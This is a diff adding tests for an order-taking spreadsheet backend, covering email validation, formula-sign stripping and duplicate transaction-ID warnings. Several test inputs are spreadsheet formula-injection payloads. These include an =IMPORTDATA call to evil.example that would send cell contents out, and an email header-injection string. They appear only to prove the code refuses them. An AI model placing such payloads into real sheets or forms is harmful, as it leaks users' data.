@@ -201,3 +201,46 @@ test('server errors are logged without the request body',()=>{
  assert.equal(out.error,'server_error');assert.ok(logs.some(l=>/doPost error/.test(l)));assert.ok(!logs.join('|').includes('Secret Person'));
 });
 test('phone-alert (ntfy) code is gone from Code.gs',()=>{assert.ok(!/ntfy|UrlFetchApp/i.test(SRC))});
+
+const login92=e=>e.call({action:'verifyOwner',password:PW}).token;
+test('email: formula-style and odd emails are refused, normal ones accepted (Batch 92)',()=>{
+ const e=env();
+ const bad=['=IMPORTDATA("https://e.co/?"&B2&"@b.co")','+1@x.com','-a@x.com','@x.com','a@b','a b@x.com','a@b.c','ali@x.com,bob@y.com','ali@x.com;bob@y.com','<a>@x.com','a@x.com\nBcc: z@y.com','a@-x.com'];
+ for(const b of bad)assert.equal(e.ctx.cleanEmail(b),'',JSON.stringify(b)+' must be refused');
+ for(const g of ['ali@x.com','ali.khan+cv@gmail.com','a_b%c@sub.domain.co.uk','A1@x-y.pk'])assert.equal(e.ctx.cleanEmail(g),g,g+' must pass');
+ assert.equal(e.ctx.cleanEmail('a'.repeat(115)+'@x.com'),'','longer than 120');
+});
+test('order with a formula in the email field: order is saved, the email is dropped, no cell starts with =',()=>{
+ const e=env();
+ const r=e.call({action:'submitOrder',name:'Bad',whatsapp:'03001234567',email:'=IMPORTDATA("https://evil.example/x?d="&B2&C2&"@b.co")',template:'t5'});
+ assert.equal(r.valid,true);
+ const row=e.tabs.Orders.rows[e.tabs.Orders.rows.length-1];
+ assert.equal(row[3],'');
+ for(const c of row)assert.ok(!/^[=+\-@]/.test(String(c))||/^\+?[\d][\d\s\-()]*$/.test(String(c)),'cell starts like a formula: '+c);
+ assert.equal(e.mails.filter(m=>m[0]&&m[0].to).length,0,'no confirmation email goes to a refused address');
+});
+test('owner paths also refuse formula emails (updateOrderEmail and Settings email)',()=>{
+ const e=env();const tok=login92(e);const evil='=HYPERLINK("http://e.co/"&A1)@x.co';
+ e.call(ORD('01'));
+ assert.equal(e.call({action:'updateOrderEmail',token:tok,rowIndex:2,email:evil}).error,'bad_email');
+ assert.equal(e.call({action:'saveSiteSettings',token:tok,password:PW,values:{email:evil}}).error,'bad_email');
+ assert.equal(e.call({action:'updateOrderEmail',token:tok,rowIndex:2,email:'new.mail@x.com'}).valid,true);
+});
+test('duplicate Transaction ID: both orders are flagged, owner email warns, audit notes it, short/different IDs are not flagged',()=>{
+ const e=env();
+ const a=e.call(ORD('01',{txn:'TX-123 456'}));const b=e.call(ORD('02',{txn:'tx123456'}));const c=e.call(ORD('03',{txn:'TX999888'}));
+ e.call(ORD('04',{txn:'T1'}));e.call(ORD('05',{txn:'T1'}));
+ const tok=login92(e);const o=e.call({action:'getOrders',token:tok}).orders;
+ const by=n=>o.find(x=>x.orderNo===n);
+ assert.deepEqual(by(a.orderNo).txnDup,[b.orderNo]);assert.deepEqual(by(b.orderNo).txnDup,[a.orderNo]);
+ assert.deepEqual(by(c.orderNo).txnDup,[]);
+ assert.deepEqual(o.filter(x=>x.txn==='T1').map(x=>x.txnDup.length),[0,0],'IDs shorter than 4 characters are not compared');
+ const mailB=e.mails.find(m=>m[0]==='owner@example.com'&&String(m[2]).includes(b.orderNo));
+ assert.match(mailB[2],/WARNING: this Transaction ID was already used in CV-/);
+ const mailA=e.mails.find(m=>m[0]==='owner@example.com'&&String(m[2]).includes(a.orderNo));assert.ok(!/WARNING/.test(mailA[2]),'first order has no warning');
+ const log=e.tabs.AuditLog.rows.map(r=>r.join('|')).join('\n');assert.match(log,/WARNING txn also used in/);
+});
+test('transaction ID cannot start with a formula-like sign',()=>{
+ const e=env();e.call(ORD('01',{txn:'-1-1+2'}));
+ assert.equal(e.tabs.Orders.rows[1][10],'1-12','the + is dropped, then the leading - is dropped');
+});
